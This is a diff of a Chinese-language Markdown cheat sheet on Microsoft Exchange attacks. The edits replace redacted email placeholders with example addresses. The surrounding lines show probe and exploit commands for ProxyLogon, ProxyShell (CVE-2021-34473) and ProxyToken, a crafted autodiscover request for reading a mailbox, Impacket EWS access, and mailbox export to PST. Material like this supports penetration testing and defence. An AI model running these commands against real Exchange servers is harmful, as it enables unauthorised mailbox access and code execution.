@@ -23,7 +23,7 @@ curl -k https://exchange.com/owa/auth/x.js
 **2. 利用脚本**  _[linux]_
 _利用ProxyLogon_
 ```
-python proxylogon.py -u https://exchange.com -e <EMAIL-REDACTED>
+python proxylogon.py -u https://exchange.com -e admin@domain.com
 获取管理员邮箱访问权限
 ```
 
@@ -50,21 +50,21 @@ CVE-2021-34473 Exchange RCE
 **1. 探测漏洞**  _[linux]_
 _探测漏洞_
 ```
-curl -k "https://exchange.com/autodiscover/autodiscover.json?@foo.com/mapi/nspi?&Email=autodiscover/<EMAIL-REDACTED>"
+curl -k "https://exchange.com/autodiscover/autodiscover.json?@foo.com/mapi/nspi?&Email=autodiscover/autodiscover.json%3f@foo.com"
 检查是否存在漏洞
 ```
 
 **2. 利用脚本**  _[linux]_
 _利用ProxyShell_
 ```
-python proxyshell.py -u https://exchange.com -e <EMAIL-REDACTED>
+python proxyshell.py -u https://exchange.com -e admin@domain.com
 获取邮箱访问并执行命令
 ```
 
 **3. 获取邮件**
 _访问邮箱_
 ```
-GET /autodiscover/autodiscover.json?@domain.com/owa/?&Email=<EMAIL-REDACTED> HTTP/1.1
+GET /autodiscover/autodiscover.json?@domain.com/owa/?&Email=admin@domain.com HTTP/1.1
 访问邮箱内容
 ```
 
@@ -120,14 +120,14 @@ curl -k https://exchange.com/autodiscover/autodiscover.xml
 _检测漏洞_
 ```
 使用ProxyToken工具:
-python proxytoken.py -u https://exchange.com -e <EMAIL-REDACTED>
+python proxytoken.py -u https://exchange.com -e user@domain.com
 检测是否存在漏洞
 ```
 
 **2. 利用漏洞**  _[linux]_
 _获取邮箱访问_
 ```
-python proxytoken.py -u https://exchange.com -e <EMAIL-REDACTED> -a
+python proxytoken.py -u https://exchange.com -e user@domain.com -a
 获取用户邮箱访问权限
 ```
 
@@ -160,7 +160,7 @@ https://exchange.com/owa
 _EWS API访问_
 ```
 使用Impacket:
-python exchanger.py domain/user:<EMAIL-REDACTED>
+python exchanger.py domain/user:password@exchange.com
 或使用EWSTools
 ```
 
@@ -176,7 +176,7 @@ _Outlook客户端_
 _导出邮箱_
 ```
 PowerShell:
-New-MailboxExportRequest -Mailbox <EMAIL-REDACTED> -FilePath "\\server\share\user.pst"
+New-MailboxExportRequest -Mailbox user@domain.com -FilePath "\\server\share\user.pst"
 导出邮箱为PST文件
 ```
 
